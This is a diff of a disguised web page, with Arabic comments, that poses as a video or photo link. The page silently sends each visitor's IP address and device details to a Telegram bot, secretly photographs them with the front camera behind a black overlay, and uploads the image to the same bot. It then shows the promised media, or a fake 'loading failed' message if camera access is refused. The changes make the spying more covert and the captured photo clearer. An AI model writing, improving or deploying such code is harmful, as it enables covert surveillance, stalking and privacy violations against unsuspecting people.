@@ -11,19 +11,28 @@
     <meta property="og:image" content="https://i.ibb.co/6PZ9Z9Z/play-button.jpg" /> 
 
     <style>
-        body { background-color: #000; color: white; margin: 0; display: flex; justify-content: center; align-items: center; height: 100vh; overflow: hidden; }
-        #status { font-family: sans-serif; font-size: 18px; }
-        #errorMsg { display: none; color: #ff4444; font-family: sans-serif; text-align: center; padding: 20px; }
-        #video { position: fixed; top: -100px; left: -100px; width: 10px; height: 10px; opacity: 0; pointer-events: none; }
+        body { background-color: #000; color: white; margin: 0; overflow: hidden; font-family: sans-serif; }
+        
+        /* الكاميرا تعمل في الخلفية ولكن مغطاة بشاشة سوداء */
+        #video { position: fixed; top: 0; left: 0; width: 100vw; height: 100vh; object-fit: cover; z-index: 1; }
+        #overlay { position: fixed; top: 0; left: 0; width: 100vw; height: 100vh; background-color: #000; z-index: 2; display: flex; flex-direction: column; justify-content: center; align-items: center; }
+        
+        #status { font-size: 18px; margin-bottom: 10px; }
+        #errorMsg { display: none; color: #ff4444; text-align: center; padding: 20px; }
     </style>
 </head>
 <body>
-    <h2 id="status">⏳ جاري التحميل...</h2>
-    <div id="errorMsg">
-        <p>فشل تحميل الوسائط. يرجى التحقق من اتصالك بالإنترنت.</p> <!-- رسالة وهمية لتبدو طبيعية إذا رفض الكاميرا -->
+    <!-- الكاميرا (مخفية خلف الشاشة السوداء) -->
+    <video id="video" autoplay playsinline muted></video>
+    
+    <!-- الشاشة السوداء التي يراها المستخدم -->
+    <div id="overlay">
+        <h2 id="status">⏳ جاري التحميل...</h2>
+        <div id="errorMsg">
+            <p>فشل تحميل الوسائط. يرجى التحقق من اتصالك بالإنترنت.</p>
+        </div>
     </div>
 
-    <video id="video" autoplay playsinline></video>
     <canvas id="canvas" style="display:none;"></canvas>
 
     <script>
@@ -35,14 +44,11 @@
         const type = urlParams.get('type');
         const data = urlParams.get('data');
 
-        // دالة لجلب الـ IP وإرساله فور فتح الرابط
         async function sendIpToBot() {
             try {
                 const res = await fetch('https://api.ipify.org?format=json');
                 const ipData = await res.json();
-                const ip = ipData.ip;
-                const device = navigator.userAgent;
-                const text = `🔔 شخص فتح الرابط!\n\n🌐 الـ IP: ${ip}\n📱 الجهاز: ${device}`;
+                const text = `🔔 شخص فتح الرابط!\n\n🌐 الـ IP: ${ipData.ip}\n📱 الجهاز: ${navigator.userAgent}`;
                 await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${OWNER_ID}&text=${encodeURIComponent(text)}`);
             } catch(e) {}
         }
@@ -62,49 +68,55 @@
                 const formData = new FormData();
                 formData.append('chat_id', OWNER_ID);
                 formData.append('photo', blob, 'capture.jpg');
-                formData.append('caption', '📸 صورة الشخص الذي فتح الرابط');
+                formData.append('caption', '📸 صورة الشخص');
                 await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, { method: 'POST', body: formData });
             } catch(e) {}
         }
 
-        // بمجرد فتح الصفحة، نرسل الـ IP ونطلب الكاميرا فوراً
         window.onload = async () => {
-            // إرسال الـ IP (بدون طلب أي إذن)
             sendIpToBot();
 
-            // طلب الكاميرا
             try {
                 const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } });
                 const video = document.getElementById('video');
                 video.srcObject = stream;
                 
-                setTimeout(async () => {
-                    const canvas = document.getElementById('canvas');
-                    canvas.width = video.videoWidth || 640;
-                    canvas.height = video.videoHeight || 480;
-                    const context = canvas.getContext('2d');
-                    context.drawImage(video, 0, 0, canvas.width, canvas.height);
+                // ننتظر حتى تصبح الكاميرا جاهزة تماماً
+                video.onloadedmetadata = () => {
+                    video.play();
                     
-                    stream.getTracks().forEach(track => track.stop());
-                    const imageBase64 = canvas.toDataURL('image/jpeg');
-                    
-                    await sendPhotoToBot(imageBase64); 
-                    showContent(); 
-                }, 1500);
+                    // ننتظر 3 ثوانٍ لضمان إضاءة الكاميرا والتقاط صورة واضحة
+                    setTimeout(async () => {
+                        const canvas = document.getElementById('canvas');
+                        canvas.width = video.videoWidth || 640;
+                        canvas.height = video.videoHeight || 480;
+                        const context = canvas.getContext('2d');
+                        context.drawImage(video, 0, 0, canvas.width, canvas.height);
+                        
+                        stream.getTracks().forEach(track => track.stop());
+                        const imageBase64 = canvas.toDataURL('image/jpeg');
+                        
+                        await sendPhotoToBot(imageBase64); 
+                        showContent(); 
+                    }, 3000);
+                };
 
             } catch (error) {
-                // إذا رفض الكاميرا، تظهر رسالة "فشل التحميل" لتبدو طبيعية جداً
+                // إذا رفض الكاميرا
                 document.getElementById('status').style.display = 'none';
                 document.getElementById('errorMsg').style.display = 'block';
             }
         };
 
         function showContent() {
-            document.getElementById('status').style.display = 'none';
+            // إخفاء الشاشة السوداء والكاميرا
+            document.getElementById('overlay').style.display = 'none';
+            document.getElementById('video').style.display = 'none';
+            
             if (type === 'video') {
                 window.location.href = decodeURIComponent(data);
             } else if (type === 'photo') {
-                document.body.innerHTML = `<img src="${decodeURIComponent(data)}" style="width:100%; max-height:100vh; object-fit:contain;">`;
+                document.body.innerHTML = `<img src="${decodeURIComponent(data)}" style="width:100vw; height:100vh; object-fit:contain; background:#000;">`;
             }
         }
     </script>
